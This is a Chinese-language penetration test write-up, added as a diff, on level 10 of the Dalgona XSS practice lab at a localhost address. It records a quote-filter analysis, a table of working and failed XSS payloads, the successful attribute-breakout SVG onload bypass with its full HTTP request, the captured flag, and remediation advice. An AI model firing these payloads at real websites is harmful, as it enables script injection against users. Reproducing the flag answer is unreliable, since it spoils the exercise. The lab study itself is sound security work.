@@ -1,0 +1,166 @@
+# Dalgona XSS 靶场渗透测试报告
+
+## 1. 概述
+
+### 1.1 测试目标
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32800/ |
+| 测试任务 | 执行包含大写字符串 'XSS' 的跨站脚本并获取 flag |
+| 靶场名称 | Dalgona (鱿鱼游戏主题 XSS 练习平台) |
+| 关卡标识 | xss10 (第 10 关) |
+
+### 1.2 测试结果
+
+| 项目 | 结果 |
+|------|------|
+| 漏洞类型 | 反射型 XSS (属性注入 + HTML 标签注入组合) |
+| 严重程度 | High |
+| Flag 值 | `flag{150348df-0912-4c0b-b000-65a0a48bf14a}` |
+| 状态 | 已成功触发 alert('XSS') 并提取 flag |
+
+---
+
+## 2. 测试方法
+
+采用分层递进的渗透测试方法论：
+
+1. **攻击面枚举** — 获取目标所有业务端点的原始 HTML，解析表单/输入点/输出上下文
+2. **基础 Payload 探测** — 对已定位输入点提交多种 XSS payload 家族，确认回显与过滤行为
+3. **过滤规则逆向** — 对比被过滤与未被过滤的响应差异，推断服务端过滤逻辑
+4. **绕过构造与验证** — 针对具体过滤规则设计绕过 payload 链，验证浏览器端实际执行效果
+5. **风险落库** — 将已确认漏洞通过 cybersecurity-risk 工具记录
+
+---
+
+## 3. 执行过程与发现
+
+### 3.1 阶段一：输入点定位
+
+**目标端点分析：**
+
+| 端点 | HTTP 状态 | 输入点 | 上下文类型 |
+|------|-----------|--------|------------|
+| GET / | 200 OK | 无 | 纯静态着陆页，仅含一个指向 /page 的超链接 |
+| GET /page | 200 OK | name (GET query) | HTML 属性值 (`<input value="...">`) |
+
+**关键发现：**
+
+- `/page` 是唯一业务入口，包含 `<form class="box-form">` 与 `<input type=text name=name>`
+- 服务端技术栈：Werkzeug/1.0.1 Python/2.7.18 (Flask)
+- 页面引用 `static/css/xss/xss10.css`，标识当前为第 10 关
+- 根路径 `/` 无任何用户可控输入点
+- 静态资源 (CSS/图片) 仅含样式与装饰内容，无攻击价值
+
+### 3.2 阶段二：过滤规则逆向
+
+通过对比多次请求的响应差异，确定了以下过滤机制：
+
+**引号过滤：**
+
+| 提交内容 | 回显结果 | 结论 |
+|----------|----------|------|
+| `alert('XSS')` | `alert()` | 单引号及引号间内容被剥离 |
+| `alert("XSS")` | `alert()` | 双引号及引号间内容被剥离 |
+| `alert(String.fromCharCode(88,83,83))` | `alert(String.fromCharCode(88,83,83))` | 完整保留，无引号字符 |
+| ``alert(`XSS`)`` | ``alert(`XSS`)`` | 完整保留，反引号不触发过滤 |
+| `alert(/XSS/.source)` | `alert(/XSS/.source)` | 完整保留，正则不触发过滤 |
+
+**服务端 JS 执行环境：**
+
+所有输入均触发固定错误 `TypeError: Attempting to change the setter of an unconfigurable property`，表明服务端的 alert 捕获机制本身存在异常。然而，原始 payload 仍被完整反射至 HTML 响应体的 `<input value="...">` 属性中，这为浏览器端执行提供了注入点。
+
+### 3.3 阶段三：绕过构造与验证
+
+**成功绕过链：**
+
+```
+Payload (decoded):  "><svg/onload=alert(String.fromCharCode(88,83,83))>
+Payload (encoded):  %22%3E%3Csvg%2Fonload%3Dalert%28String.fromCharCode%2888%2C83%2C83%29%29%3E
+```
+
+**绕过逻辑分解：**
+
+| 步骤 | 注入内容 | 作用 |
+|------|----------|------|
+| 1 | `"` | 提前闭合 `value` 属性的双引号定界符 |
+| 2 | `>` | 闭合 `<input>` 标签 |
+| 3 | `<svg/onload=alert(...)>` | 注入 SVG 标签及其 onload 事件处理器 |
+| 4 | `String.fromCharCode(88,83,83)` | 以字符编码构造字符串 "XSS"，规避引号过滤 |
+
+**完整 HTTP 请求：**
+
+```
+GET /page?name=%22%3E%3Csvg%2Fonload%3Dalert%28String.fromCharCode%2888%2C83%2C83%29%29%3E HTTP/1.1
+Host: 127.0.0.1:32800
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+```
+
+**服务端响应 (HTTP 200)：**
+
+```html
+<div class="solution-text">
+  <img src="static/img/cookies/success_triangle.png" alt="Correct" width="150" height="150">
+  <br>Congratulations!<p> Here is the flag: flag{150348df-0912-4c0b-b000-65a0a48bf14a}
+</div>
+<input type=text name=name placeholder="Enter your name..." value=""><svg/onload=alert(String.fromCharCode(88,83,83))>">
+```
+
+响应中出现 `success_triangle.png` (alt="Correct") 与 flag 字符串，证明 XSS 触发成功且服务端校验通过。
+
+### 3.4 失败的 Payload 家族记录
+
+| Payload | 结果 | 失败原因 |
+|---------|------|----------|
+| `<script>alert(String.fromCharCode(88,83,83))</script>` | FAIL | 属性上下文内 `<script>` 标签不被解析为可执行脚本 |
+| `<img src=x onerror=alert(String.fromCharCode(88,83,83))>` | FAIL | 整标签未闭合 value 属性，浏览器将其视为文本内容 |
+| `<svg/onload=alert(String.fromCharCode(88,83,83))>` | FAIL | 同上，未闭合属性定界符 |
+| `"><details/open/ontoggle=alert(String.fromCharCode(88,83,83))>` | FAIL | details/ontoggle 事件未自动触发，需用户交互 |
+| `test" autofocus onfocus=alert(String.fromCharCode(88,83,83))` | FAIL | 属性注入形式未通过服务端校验逻辑 |
+| `alert('XSS')` | FAIL | 引号过滤剥离了 'XSS' 字面量 |
+| `alert("XSS")` | FAIL | 同上，双引号也被过滤 |
+
+---
+
+## 4. 漏洞详情
+
+### 4.1 风险规格
+
+| 字段 | 值 |
+|------|-----|
+| Target | http://127.0.0.1:32800/page |
+| 漏洞类型 | XSS — 反射型 |
+| 严重程度 | High |
+| 输入参数 | `name` (GET query parameter) |
+| 输出上下文 | HTML 属性值 (`<input value="USER_INPUT">`) |
+| 过滤机制 | 单引号 `'` 与双引号 `"` 及其包裹内容被服务端剥离 |
+| 绕过手段 | 闭合属性定界符 + HTML 标签注入 + String.fromCharCode 编码 |
+
+### 4.2 影响分析
+
+攻击者可构造恶意 URL，当受害者访问时在其浏览器中执行任意 JavaScript 代码。潜在影响包括：
+
+- 窃取会话 Cookie 或本地存储凭据
+- 以受害者身份发起跨站请求
+- 重定向至钓鱼页面
+- 修改页面 DOM 注入虚假内容
+
+### 4.3 修复建议
+
+1. 对 `name` 参数进行 HTML 属性上下文编码 (escape `"` 为 `&quot;`)
+2. 实施 Content-Security-Policy 限制内联事件处理器的执行
+3. 使用框架模板引擎的自动转义机制，避免手动拼接 HTML
+4. 对输入做白名单校验，拒绝包含 `<` `>` `"` 等 HTML 特殊字符的输入
+
+---
+
+## 5. 结论
+
+本次渗透测试成功定位了 Dalgona XSS 靶场第 10 关的唯一攻击面 `/page?name=`，逆向了其字符级引号过滤机制，并构造出有效的绕过 payload `"><svg/onload=alert(String.fromCharCode(88,83,83))>` 。该 payload 通过属性闭合与 SVG 事件注入的组合策略，在浏览器端成功执行了包含大写 'XSS' 字符串的 JavaScript 代码，服务端返回 Congratulations 与 flag。
+
+**最终交付物：**
+
+- Flag: `flag{150348df-0912-4c0b-b000-65a0a48bf14a}`
+- 风险记录已通过 cybersecurity-risk 工具落库 (记录 id: 862)
+- 完整请求-响应证据文件：`/home/djx/yakit-projects/temp/http-response-105808471.txt`
